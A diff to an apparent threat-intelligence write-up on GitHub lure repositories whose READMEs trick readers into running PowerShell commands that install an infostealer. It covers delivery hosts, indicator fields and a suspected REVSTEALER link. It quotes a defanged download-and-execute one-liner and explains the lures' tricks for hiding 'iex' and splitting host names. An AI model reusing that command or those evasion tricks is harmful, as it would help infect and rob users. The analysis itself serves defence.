@@ -14,7 +14,9 @@ irm hxxps://windows-defender[.]cc/updater/Fix.ps1 | &(gcm i*x)
 
 The wildcard in `gcm i*x` finds PowerShell's `iex` alias, so the word never appears in the README. The devtools8[.]lol lure finds the alias by another lookup, and the power-shell[.]cc ones spell the command out in full. The monolit[.]sbs ones split the host name in two so it never appears as one string.
 
-Below the command, a troubleshooting section tells the reader to pause real-time antivirus protection and run the setup again. Of the 94 command READMEs saved, only the 23 for windows-defender[.]cc ask for an administrator terminal. A few lure repositories carry no command and point to the owner's GitHub Pages site. How that variant delivers anything is not known.
+Below the command, a troubleshooting section tells the reader to pause real-time antivirus protection and run the setup again. Of the 94 command READMEs saved, the 23 for windows-defender[.]cc ask for an administrator terminal. The git-software[.]cc repository shown below asks for one too. A few lure repositories carry no command and point to the owner's GitHub Pages site. Repositories of this kind whose pages were followed are described in [github-lure-page-hops](../github-lure-page-hops/). For any others, where the page leads is not known.
+
+For toolget2[.]lol GitHub showed its 404 page. The hosts table still counts that repository as up.
 
 ![Example lure repository page for windows\-defender\[\.\]cc](images/cdc54cac7f9e.png)
 
@@ -40,17 +42,13 @@ Below the command, a troubleshooting section tells the reader to pause real-time
 
 *Example lure repository for devtools8\[\.\]lol captured on 2026\-11\-30\.*
 
-![Example lure repository page for toolget2\[\.\]lol](images/0b3cebc7b18b.png)
-
-*Example lure repository for toolget2\[\.\]lol captured on 2026\-11\-30\.*
-
 ![Example lure repository page for git\-software\[\.\]cc](images/50aaf1422a01.png)
 
 *Example lure repository for git\-software\[\.\]cc captured on 2026\-11\-30\.*
 
 ## The hosts
 
-Each command lure names a delivery host. Three also carry a macOS command for a second host. The table shows the hosts on 2026-11-30. More than 400 lure repositories are listed in this case's indicator file. The earliest date comes from a repository's first commit where its history was pulled, and from GitHub's push time otherwise. For monolit[.]sbs the earliest date is the first lure content in repositories that name it now. Runs in public sandboxes are covered under the download chain.
+Each command lure names a delivery host. Some also carry a macOS command for a second host: appget29[.]tools in three quickrun31[.]cc lures, and pkgload2[.]tools in lures for pkgsetup[.]cc. The table shows the hosts on 2026-11-30. Some of the repositories it counts are not in `indicators.csv`, and some had no status yet. More than 400 lure repositories are listed in this case's indicator file. The earliest date comes from a repository's first commit where its history was pulled, and from GitHub's push time otherwise. For monolit[.]sbs the earliest date is the first lure content in repositories that name it now. Runs in public sandboxes are covered under the download chain.
 
 | Host | Repos | Earliest (first commit, else push) | Up | Loader script |
 |---|---|---|---|---|
@@ -146,7 +144,7 @@ The unpacker the loader downloads is reported to be a genuine UnRAR build and is
 
 ## Family link
 
-The first build's contract was created by a wallet that has created many contracts since 2026-10-08. That all of them are resolvers of this kind is an inference. A sibling build from the same download host was analysed first by Ethan Kawley (GitHub repository Ethan-Ka/toolget2-malware-analysis, 2026-11-03). Its contract comes from the same wallet, and its server is listed in the indicator table as his finding. Kawley calls the family of his build unconfirmed and treats REVSTEALER as a low-to-medium-confidence lead, noting that the contract in Elastic's report was created by a different wallet.
+The first build's contract was created by a wallet that has created many contracts since 2026-10-08. That all of them are resolvers of this kind is an inference. Four more builds whose contracts came from this wallet are described in [fake-desktop-app-share-links](../fake-desktop-app-share-links/). A sibling build from the same download host was analysed first by Ethan Kawley (GitHub repository Ethan-Ka/toolget2-malware-analysis, 2026-11-03). Its contract comes from the same wallet, and its server is listed in `indicators.csv` as a third-party report. Kawley calls the family of his build unconfirmed and treats REVSTEALER as a low-to-medium-confidence lead, noting that the contract in Elastic's report was created by a different wallet.
 
 Much of the reported behaviour overlaps Elastic Security Labs' description of REVSTEALER, with differences. Elastic's public YARA rules do not match this sample, so the family is an inference. The comparison below sets Elastic Security Labs' analysis of REVSTEALER, published on 2026-09-02, against the static pass. The static pass means analysis sessions that read the sample's code without running it. In the quoted text, "my sample" is the first build, from the devtools8[.]lol chain.
 
@@ -175,8 +173,8 @@ The lures had been written up before. The researcher Zero-winter described fake 
 
 ## Reading the indicators
 
-- `lure_delivery_domain`, `next_stage_host`, `stealer_c2`: hosts. Six delivery hosts (`windows-defender[.]cc`, `power-shell[.]cc`, `powershell[.]lat`, `ps-ps[.]cc`, `git-software[.]cc`, `fastpkg64[.]cc`) are known only from README text, and their scripts were never retrieved here. The power-shell[.]cc command was sent to Triage on 2026-11-20 and the host returned nothing.
-- `lure_repo`: the GitHub repositories carrying the lure; the up column of the hosts table gives their latest status. They are evidence and a takedown list, and say nothing about who owns the accounts.
+- `lure_delivery_domain`, `next_stage_host`, `stealer_c2`: hosts. Six delivery hosts (`windows-defender[.]cc`, `power-shell[.]cc`, `powershell[.]lat`, `ps-ps[.]cc`, `git-software[.]cc`, `fastpkg64[.]cc`) are known only from README text, and their scripts were never retrieved here. The power-shell[.]cc command was sent to Triage on 2026-11-20 and the host returned nothing. `bloodcheats[.]biz` was linked outside a command. Its pages offered no download when they were loaded, and nothing was retrieved from it.
+- `lure_repo`: the GitHub repositories carrying the lure; the up column of the hosts table gives their status on 2026-11-30, and `indicators.csv` has the current one. They are evidence and a takedown list, and say nothing about who owns the accounts.
 - `lure_commit_author`: the author address on the earliest commit that added the lure command. The commits behind the addresses listed on 2026-12-07 were all made in the browser, so each carries the address of the account that was signed in. If that account was taken over, the address belongs to the victim. They do not show who runs the lures, and they are not a list of malicious senders.
 - `dead_drop`, `resolver_contract`: a page on a public publishing service and a contract on a public blockchain. Block the specific page or watch for the specific call, and leave the services themselves open.
 - `deployer_wallet`: kit scope. Whether the wallet belongs to one operator or to a service used by many is not known.
